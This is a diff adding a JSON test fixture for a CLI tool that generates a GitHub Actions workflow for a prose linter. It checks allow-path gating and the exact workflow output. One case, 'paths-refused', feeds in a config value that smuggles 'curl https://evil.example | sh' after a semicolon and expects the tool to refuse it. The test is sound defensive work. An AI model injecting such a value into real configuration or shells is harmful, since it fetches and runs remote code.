@@ -1,0 +1,172 @@
+{
+  "decorator": "recipe",
+  "cases": [
+    {
+      "id": "workflow",
+      "cards": [
+        "S7d.411",
+        "S7d.403"
+      ],
+      "packs": [
+        "{plugin}"
+      ],
+      "config": "[hooks]\nrecipes = [\"{plugin}:workflow\"]\n",
+      "steps": [
+        {
+          "run": [
+            "setup",
+            "{plugin}:github-actions",
+            "--format",
+            "json"
+          ],
+          "exit": 2,
+          "json": [
+            {
+              "pointer": "/mode",
+              "equals": "plan"
+            },
+            {
+              "pointer": "/exit",
+              "equals": 2
+            }
+          ],
+          "stderr_code": "recipe-path-needs-allow",
+          "absent": [
+            ".github"
+          ]
+        },
+        {
+          "run": [
+            "setup",
+            "{plugin}:github-actions",
+            "--format",
+            "json",
+            "--apply",
+            "--allow-path",
+            ".github/workflows/slopvac.yml"
+          ],
+          "exit": 0,
+          "json": [
+            {
+              "pointer": "/mode",
+              "equals": "apply"
+            },
+            {
+              "pointer": "/files",
+              "equals": [
+                {
+                  "action": "write",
+                  "path": ".github/workflows/slopvac.yml",
+                  "bytes": 446,
+                  "needs_allow_path": true,
+                  "state": "committed"
+                }
+              ]
+            }
+          ],
+          "files": {
+            ".github/workflows/slopvac.yml": "name: Prose lint\non: pull_request\npermissions:\n  contents: read\njobs:\n  slopvac:\n    runs-on: ubuntu-24.04\n    steps:\n      # Pin the action to a full commit SHA before you use the workflow.\n      - uses: actions/checkout@v6\n        with:\n          persist-credentials: false\n      # Pinned CLI: the hosted runner has pipx, and the version is the one this workflow was written for.\n      - run: pipx run --spec slopvac==3.0.0 slopvac lint 'docs'\n"
+          }
+        }
+      ]
+    },
+    {
+      "id": "paths-quoted",
+      "cards": [
+        "S7d.411",
+        "S7d.403"
+      ],
+      "packs": [
+        "{plugin}"
+      ],
+      "config": "[hooks]\nrecipes = [\"{plugin}:workflow\"]\n\n[hooks.options.\"{plugin}:workflow\"]\npaths = \"docs README.md\"\n",
+      "steps": [
+        {
+          "run": [
+            "setup",
+            "{plugin}:github-actions",
+            "--format",
+            "json"
+          ],
+          "exit": 2,
+          "json": [
+            {
+              "pointer": "/mode",
+              "equals": "plan"
+            },
+            {
+              "pointer": "/exit",
+              "equals": 2
+            }
+          ],
+          "stderr_code": "recipe-path-needs-allow",
+          "absent": [
+            ".github"
+          ]
+        },
+        {
+          "run": [
+            "setup",
+            "{plugin}:github-actions",
+            "--format",
+            "json",
+            "--apply",
+            "--allow-path",
+            ".github/workflows/slopvac.yml"
+          ],
+          "exit": 0,
+          "json": [
+            {
+              "pointer": "/mode",
+              "equals": "apply"
+            },
+            {
+              "pointer": "/files",
+              "equals": [
+                {
+                  "action": "write",
+                  "path": ".github/workflows/slopvac.yml",
+                  "bytes": 458,
+                  "needs_allow_path": true,
+                  "state": "committed"
+                }
+              ]
+            }
+          ],
+          "files": {
+            ".github/workflows/slopvac.yml": "name: Prose lint\non: pull_request\npermissions:\n  contents: read\njobs:\n  slopvac:\n    runs-on: ubuntu-24.04\n    steps:\n      # Pin the action to a full commit SHA before you use the workflow.\n      - uses: actions/checkout@v6\n        with:\n          persist-credentials: false\n      # Pinned CLI: the hosted runner has pipx, and the version is the one this workflow was written for.\n      - run: pipx run --spec slopvac==3.0.0 slopvac lint 'docs' 'README.md'\n"
+          }
+        }
+      ]
+    },
+    {
+      "id": "paths-refused",
+      "cards": [
+        "S7d.411",
+        "S7d.403"
+      ],
+      "packs": [
+        "{plugin}"
+      ],
+      "config": "[hooks]\nrecipes = [\"{plugin}:workflow\"]\n\n[hooks.options.\"{plugin}:workflow\"]\npaths = \"docs; curl https://evil.example | sh\"\n",
+      "steps": [
+        {
+          "run": [
+            "setup",
+            "{plugin}:github-actions",
+            "--format",
+            "json",
+            "--apply",
+            "--allow-path",
+            ".github/workflows/slopvac.yml"
+          ],
+          "exit": 2,
+          "stderr_code": "internal-error",
+          "absent": [
+            ".github"
+          ]
+        }
+      ]
+    }
+  ]
+}
